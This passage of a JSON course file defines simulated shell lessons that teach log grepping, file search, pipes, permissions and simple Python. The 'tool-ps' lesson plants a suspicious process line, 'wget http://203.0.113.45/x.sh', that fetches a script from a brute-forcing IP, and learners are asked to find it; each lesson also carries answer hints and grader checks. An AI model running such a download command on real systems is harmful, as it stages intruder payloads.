+    "content": "Oct 14 02:13:21 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:13:24 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:14:02 web-01 sshd[1261]: Failed password for invalid user admin from 203.0.113.45 port 51030 ssh2\nOct 14 02:19:47 web-01 sshd[1296]: Accepted password for backup from 203.0.113.45 port 51122 ssh2\nOct 14 02:21:03 web-01 sshd[1301]: Failed password for analyst from 203.0.113.45 port 51140 ssh2"
+   }
+  },
+  "tasks": [
+   {
+    "id": "fail",
+    "text": "Show the lines in /var/log/auth.log that contain Failed.",
+    "hint": "grep Failed /var/log/auth.log",
+    "nudge": "grep takes the word, then the file.",
+    "why": "A log is mostly noise. grep prints only the lines that contain the word you asked for.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "grep Failed /var/log/auth.log",
+      "Prints the four Failed lines and skips the Accepted one."
+     ]
+    ],
+    "check": {
+     "grep": {
+      "file": "/var/log/auth.log",
+      "match": "Failed"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-find",
+  "safety": "sim",
+  "title": "Find the retention rule",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 6,
+  "skill": "Find a file when you only know its name",
+  "card": "The file is called retention.conf",
+  "intro": "A note says the backup retention rule is in a file called retention.conf. It does not say which folder. Find the full path.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/var": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/backups": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/backups/nightly": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/backups/nightly/retention.conf": {
+    "type": "file",
+    "owner": "root",
+    "mode": "rw-r--r--",
+    "content": "keep: 14\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "name",
+    "text": "Find the full path of the file named retention.conf.",
+    "hint": "find / -name retention.conf",
+    "nudge": "Search from the top of the machine, by the file's name. You do not know the folder.",
+    "why": "Logs and config files are not in your home folder. Searching by name is faster than opening every folder.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "find / -name retention.conf",
+      "Starts at / and prints the one path whose name is retention.conf."
+     ]
+    ],
+    "check": {
+     "found": "/var/backups/nightly/retention.conf"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-pipe",
+  "safety": "sim",
+  "title": "Count the failures",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 8,
+  "skill": "Join two commands so the second reads the first",
+  "card": "Send the matches into a counter",
+  "intro": "You already know how to find the Failed lines. Now count them without counting by hand.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/var": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log/auth.log": {
+    "type": "file",
+    "owner": "root",
+    "mode": "rw-r--r--",
+    "content": "Oct 14 02:13:21 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:13:24 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:14:02 web-01 sshd[1261]: Failed password for invalid user admin from 203.0.113.45 port 51030 ssh2\nOct 14 02:19:47 web-01 sshd[1296]: Accepted password for backup from 203.0.113.45 port 51122 ssh2\nOct 14 02:21:03 web-01 sshd[1301]: Failed password for analyst from 203.0.113.45 port 51140 ssh2"
+   }
+  },
+  "tasks": [
+   {
+    "id": "count",
+    "text": "Count how many lines in /var/log/auth.log contain Failed.",
+    "hint": "grep Failed /var/log/auth.log | wc -l",
+    "nudge": "The | sends the first command's output into the second. wc -l counts lines.",
+    "why": "Piping means you don't copy the lines out and count them yourself.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "grep Failed /var/log/auth.log | wc -l",
+      "grep selects the lines, wc -l counts them."
+     ]
+    ],
+    "check": {
+     "piped": [
+      "grep",
+      "wc"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-fix",
+  "safety": "sim",
+  "title": "The backup will not run",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 10,
+  "skill": "See why a script is refused, then mark it runnable",
+  "card": "Make the script runnable, then run it",
+  "intro": "The backup script is in your home folder. Running it is refused. Find out why, fix it, and run it.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/backup.sh": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "#!/bin/bash\necho Backup complete.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "run",
+    "text": "Make backup.sh runnable and run it.",
+    "hint": "chmod +x backup.sh, then ./backup.sh",
+    "nudge": "List the file in long form. The mark that lets it run is missing. Add that mark, then run it from this folder.",
+    "why": "A file you can read is not a file you can run. The x mark is what the shell checks.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "chmod +x backup.sh",
+      "Adds execute permission. You own the file, so this is allowed."
+     ],
+     [
+      "web-01",
+      "pc",
+      "./backup.sh",
+      "Runs it. ./ is required: the shell will not run a program from the current folder by name alone."
+     ]
+    ],
+    "check": {
+     "executed": "/home/analyst/backup.sh"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-run",
+  "safety": "sim",
+  "title": "Run the script",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 8,
+  "skill": "Read a short Python script and run it",
+  "card": "Read it first, then run it",
+  "intro": "Someone left a Python script in your home folder. Read it, then run it with python3. Do not run a script you have not read.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/hello.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "print(\"The backup did not run\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read hello.py.",
+    "hint": "cat hello.py",
+    "nudge": "Same as any other file: print it before you run it.",
+    "why": "A script is a file. Reading it tells you what it will do.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat hello.py",
+      "Prints one line: a print of a sentence."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/hello.py"
+    }
+   },
+   {
+    "id": "run",
+    "text": "Run hello.py with python3.",
+    "hint": "python3 hello.py",
+    "nudge": "python3 takes the file name.",
+    "why": "python3 runs the file. The sentence in the script is what comes back.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 hello.py",
+      "Runs the script. It prints the sentence and nothing else."
+     ]
+    ],
+    "check": {
+     "py": "/home/analyst/hello.py"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-count",
+  "safety": "sim",
+  "title": "Count with a script",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 10,
+  "skill": "Run a Python script that reads a log",
+  "card": "Run the script that counts Failed lines",
+  "intro": "count.py reads the auth log and prints how many lines contain Failed. Read it, then run it.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/var": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log/auth.log": {
+    "type": "file",
+    "owner": "root",
+    "mode": "rw-r--r--",
+    "content": "Oct 14 02:13:21 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:13:24 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:14:02 web-01 sshd[1261]: Failed password for invalid user admin from 203.0.113.45 port 51030 ssh2\nOct 14 02:19:47 web-01 sshd[1296]: Accepted password for backup from 203.0.113.45 port 51122 ssh2\nOct 14 02:21:03 web-01 sshd[1301]: Failed password for analyst from 203.0.113.45 port 51140 ssh2"
+   },
+   "/home/analyst/count.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "n = 0\nfor line in open(\"/var/log/auth.log\"):\n    if \"Failed\" in line:\n        n = n + 1\nprint(n)\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read count.py.",
+    "hint": "cat count.py",
+    "nudge": "Read the loop before you run it.",
+    "why": "The script opens the log, keeps lines that contain Failed, and prints the count.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat count.py",
+      "Shows the loop. n starts at 0 and grows by one for each matching line."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/count.py"
+    }
+   },
+   {
+    "id": "run",
+    "text": "Run count.py.",
+    "hint": "python3 count.py",
+    "nudge": "Same as the last script: python3 and the file name.",
+    "why": "Running it is the check that you understood which file it reads.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 count.py",
+      "Prints 4, one for each Failed line. The Accepted line is not counted."
+     ]
+    ],
+    "check": {
+     "py": "/home/analyst/count.py"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-perms",
+  "safety": "sim",
+  "title": "Stop others reading it",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 8,
+  "skill": "Take read permission away from everyone else",
+  "card": "The pay file is readable by the whole server",
+  "intro": "secret.txt is your pay note. Anyone on this server can open it. Stop that.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/secret.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "Pay file for the analyst. Do not leave this readable by everyone.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "lock",
+    "text": "Stop everyone else reading secret.txt.",
+    "hint": "chmod o-r secret.txt",
+    "nudge": "Others can still read it. Take that read mark away from everyone who is not you.",
+    "why": "The last three marks are everyone else. An r there means the whole server can open the file.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "chmod o-r secret.txt",
+      "Removes read from others. ls -l then shows rw-r-----."
+     ]
+    ],
+    "check": {
+     "mode": {
+      "path": "/home/analyst/secret.txt",
+      "mode": "rw-r-----"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-ps",
+  "safety": "sim",
+  "title": "What is running?",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 8,
+  "skill": "List processes and keep the one that should not be there",
+  "card": "One process is fetching a file you did not ask for",
+  "intro": "Something on this machine is downloading a file. Find that process and show only its line.",
+  "simplification": "A simulated Ubuntu-style shell. ps prints a fixed list for this machine. top is not modelled.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "procs": [
+   "USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND",
+   "root           1  0.0  0.1  16840  2048 ?        Ss   Oct14   0:01 /sbin/init",
+   "root         640  0.0  0.1  12300  1800 ?        Ss   Oct14   0:00 /usr/sbin/sshd",
+   "analyst     2104  0.1  0.2  14880  4096 ?        S    02:21   0:00 wget http://203.0.113.45/x.sh",
+   "analyst     1450  0.0  0.1  14820  3200 pts/0    Ss   08:47   0:00 -bash"
+  ],
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   }
+  },
+  "tasks": [
+   {
+    "id": "odd",
+    "text": "One process is fetching a file from the internet. Show only that line.",
+    "hint": "ps aux | grep wget",
+    "nudge": "List what is running, then keep the line that is fetching a file.",
+    "why": "ps shows what the machine is doing now. A download you did not start is the line to keep.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "ps aux | grep wget",
+      "ps lists the processes. grep keeps the one that is fetching a file."
+     ]
+    ],
+    "check": {
+     "ps": "wget"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-edit",
+  "safety": "sim",
+  "title": "Change one line",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 10,
+  "skill": "Change one sentence in a script, then run it",
+  "card": "The sentence is wrong. Change it, then run it",
+  "intro": "hello.py says the backup did not run. The backup finished. Change that sentence, then run the script.",
+  "simplification": "A simulated Ubuntu-style shell. sed only replaces one value: sed -i 's/old/new/' file. There is no editor.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/hello.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "print(\"The backup did not run\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read hello.py.",
+    "hint": "cat hello.py",
+    "nudge": "Print the file before you change it.",
+    "why": "You need the exact words before you can replace them.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat hello.py",
+      "Prints the sentence that is wrong."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/hello.py"
+    }
+   },
+   {
+    "id": "change",
+    "text": "Change \"did not run\" to \"finished\" in hello.py.",
+    "hint": "sed -i 's/did not run/finished/' hello.py",
+    "nudge": "Replace the words did not run with finished, in the file itself.",
+    "why": "The script is a file. Changing the sentence changes what it will print.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sed -i 's/did not run/finished/' hello.py",
+      "Replaces the first matching words and writes the file back."
+     ]
+    ],
+    "check": {
+     "contains": {
+      "path": "/home/analyst/hello.py",
+      "text": "The backup finished"
+     }
+    }
+   },
+   {
+    "id": "run",
+    "text": "Run hello.py and get the new sentence back.",
+    "hint": "python3 hello.py",
+    "nudge": "Run it again after the file has changed.",
+    "why": "Running it is the check that the new sentence is what the script prints.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 hello.py",
+      "Prints The backup finished."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/hello.py",
+      "out": "The backup finished"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-if",
+  "safety": "sim",
+  "title": "Only if it matches",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 8,
+  "skill": "Change the word an if is looking for, then run it",
+  "card": "The if is looking for the wrong word",
+  "intro": "gate.py only prints when the word it is looking for is in the line. Right now it is looking for the wrong word. Read it, change that word, then run it.",
+  "simplification": "A simulated Ubuntu-style shell. This Python only understands if \"text\" in name: and the indented print under it. sed only replaces one value.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/gate.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "line = \"Failed password for root\"\nif \"Accepted\" in line:\n    print(\"blocked\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read gate.py.",
+    "hint": "cat gate.py",
+    "nudge": "Print the file. Look at the word the if is waiting for.",
+    "why": "The indented print only runs when that word is in the line.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat gate.py",
+      "The line says Failed. The if is looking for Accepted, so the print would be skipped."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/gate.py"
+    }
+   },
+   {
+    "id": "change",
+    "text": "Change the if so it looks for Failed.",
+    "hint": "sed -i 's/Accepted/Failed/' gate.py",
+    "nudge": "The if is looking for Accepted. That word is not in the line. Change it to Failed.",
+    "why": "An if only runs the indented lines when the test is true.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sed -i 's/Accepted/Failed/' gate.py",
+      "Replaces Accepted with Failed in the if. The line already contains Failed."
+     ]
+    ],
+    "check": {
+     "contains": {
+      "path": "/home/analyst/gate.py",
+      "text": "if \"Failed\" in line"
+     }
+    }
+   },
+   {
+    "id": "run",
+    "text": "Run gate.py. It should print blocked.",
+    "hint": "python3 gate.py",
+    "nudge": "Run the file once the if matches.",
+    "why": "blocked means the if was true and the indented print ran.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 gate.py",
+      "Prints blocked and nothing else."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/gate.py",
+      "out": "blocked"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-write",
+  "safety": "sim",
+  "title": "Write the script",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 15,
+  "skill": "Type a short Python script and run it",
+  "card": "The file is empty. You type the script",
+  "intro": "accepted.py is empty. Nothing is filled in for you. The log is /var/log/auth.log. Write a script that prints how many lines contain Accepted, save it, then run it.",
+  "simplification": "The box writes one file on this simulated machine. It is not nano, and it is not your computer. Python still only runs the lines named above the box.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "editor": {
+   "path": "/home/analyst/accepted.py",
+   "note": "Save writes this file. Then run it at the prompt. Use four spaces, not a tab. This Python only knows names, text, numbers, print, n = n + 1, for line in open(path):, if \"text\" in name:, if name == \"text\":, if name != \"text\": and else: under that if."
+  },
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/var": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log/auth.log": {
+    "type": "file",
+    "owner": "root",
+    "mode": "rw-r--r--",
+    "content": "Oct 14 02:13:21 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:13:24 web-01 sshd[1250]: Failed password for root from 203.0.113.45 port 51001 ssh2\nOct 14 02:14:02 web-01 sshd[1261]: Failed password for invalid user admin from 203.0.113.45 port 51030 ssh2\nOct 14 02:19:47 web-01 sshd[1296]: Accepted password for backup from 203.0.113.45 port 51122 ssh2\nOct 14 02:21:03 web-01 sshd[1301]: Failed password for analyst from 203.0.113.45 port 51140 ssh2"
+   },
+   "/home/analyst/accepted.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": ""
+   }
+  },
+  "tasks": [
+   {
+    "id": "write",
+    "text": "Write accepted.py so it prints how many log lines contain Accepted, then run it.",
+    "hint": "python3 accepted.py",
+    "nudge": "The file is empty. Count the lines that contain Accepted, the way the last script counted Failed. Save the box, then run the file.",
+    "why": "You typed the script. Running it is the check that it reads the log. One Accepted line prints 1.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 accepted.py",
+      "Runs the file you saved. One Accepted line, so it prints 1."
+     ]
+    ],
+    "check": {
+     "wrote": {
+      "path": "/home/analyst/accepted.py",
+      "out": "1",
+      "has": [
+       "for ",
+       "open(",
+       "Accepted",
+       "n = n + 1",
+       "print("
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-else",
+  "safety": "sim",
+  "title": "The other result",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 8,
+  "skill": "See both results of an if",
+  "card": "One word if it matches, another if it does not",
+  "intro": "branch.py prints blocked when the word is in the line, and clear when it is not. Read it, run it, then change the word so you get the other result.",
+  "simplification": "This Python only adds else: directly under if \"text\" in name:. No elif, and no other test.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/branch.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "line = \"Failed password for root\"\nif \"Failed\" in line:\n    print(\"blocked\")\nelse:\n    print(\"clear\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read branch.py.",
+    "hint": "cat branch.py",
+    "nudge": "Print the file. There are two prints: one under the if, one under the else.",
+    "why": "else is the result when the if is not true.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat branch.py",
+      "The if looks for Failed, which is in the line, so the first print is the one that runs."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/branch.py"
+    }
+   },
+   {
+    "id": "match",
+    "text": "Run branch.py. It prints blocked.",
+    "hint": "python3 branch.py",
+    "nudge": "Run it as it is. The word it looks for is in the line.",
+    "why": "blocked means the if was true, so the else was skipped.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 branch.py",
+      "Prints blocked."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/branch.py",
+      "out": "blocked"
+     }
+    }
+   },
+   {
+    "id": "change",
+    "text": "Change the if so it looks for Accepted.",
+    "hint": "sed -i 's/if \"Failed\"/if \"Accepted\"/' branch.py",
+    "nudge": "The line still says Failed. Make the if look for Accepted, so it is no longer true.",
+    "why": "Once the if is false, the else print is the one that runs.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sed -i 's/if \"Failed\"/if \"Accepted\"/' branch.py",
+      "Only the if changes. The line still contains Failed."
+     ]
+    ],
+    "check": {
+     "contains": {
+      "path": "/home/analyst/branch.py",
+      "text": "if \"Accepted\" in line"
+     }
+    }
+   },
+   {
+    "id": "other",
+    "text": "Run branch.py again. It prints clear.",
+    "hint": "python3 branch.py",
+    "nudge": "Run it again now that the if does not match.",
+    "why": "clear means the else ran.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 branch.py",
+      "Prints clear."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/branch.py",
+      "out": "clear"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-drill-rm",
+  "safety": "sim",
+  "title": "Remove the old note",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 4,
+  "skill": "Delete a file",
+  "card": "The old note is in the way",
+  "intro": "old.txt is an old handover. Remove it. This is one extra task, not a new path.",
+  "simplification": "A simulated Ubuntu-style shell. Removing a file here does not touch your computer. There is no recycle bin.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/old.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "Old handover. Safe to remove.\n"
+   },
+   "/home/analyst/notes": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   }
+  },
+  "tasks": [
+   {
+    "id": "remove",
+    "text": "Remove old.txt. Leave the notes folder.",
+    "hint": "rm old.txt",
+    "nudge": "Delete the file named old.txt. A folder needs a different mark, so the notes folder stays.",
+    "why": "A file you delete here is gone. Check the name before you do it.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "rm old.txt",
+      "Deletes the file. The notes folder is not named, so it stays."
+     ]
+    ],
+    "check": {
+     "missing": "/home/analyst/old.txt",
+     "keep": "/home/analyst/notes"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-drill-branch",
+  "safety": "sim",
+  "title": "Flip the line",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 6,
+  "skill": "Make the other branch run",
+  "card": "The line matches. Make it not match",
+  "intro": "status.py prints in when the line is an accepted login, and out when it is not. The line is accepted. Change it so the other word prints. One extra task, not a new path.",
+  "simplification": "This Python only understands if \"text\" in name: and else: under it. sed only replaces one value.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/status.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "line = \"Accepted password for backup\"\nif \"Accepted\" in line:\n    print(\"in\")\nelse:\n    print(\"out\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "change",
+    "text": "Change the line so it is a failed login, not an accepted one.",
+    "hint": "sed -i 's/Accepted password/Failed password/' status.py",
+    "nudge": "Change the words on the line. Leave the if looking for Accepted.",
+    "why": "The if stays the same. The line is what changes, so the else can run.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sed -i 's/Accepted password/Failed password/' status.py",
+      "The line now says Failed. The if still looks for Accepted."
+     ]
+    ],
+    "check": {
+     "contains": {
+      "path": "/home/analyst/status.py",
+      "text": "Failed password"
+     }
+    }
+   },
+   {
+    "id": "run",
+    "text": "Run status.py. It prints out.",
+    "hint": "python3 status.py",
+    "nudge": "Run the file once the line no longer matches.",
+    "why": "out means the else ran.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 status.py",
+      "Prints out."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/status.py",
+      "out": "out"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-where",
+  "safety": "sim",
+  "title": "Where am I?",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Print the folder and list its names",
+  "card": "The folder, then the names in it",
+  "intro": "You are at a Windows command prompt. Before you open anything, find out where you are and what is here.",
+  "simplification": "A simulated command prompt with a small set of folders. It is not your PC. dir lists names. It does not show the volume header a real prompt prints.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "where",
+    "text": "Print the folder you are in.",
+    "hint": "cd",
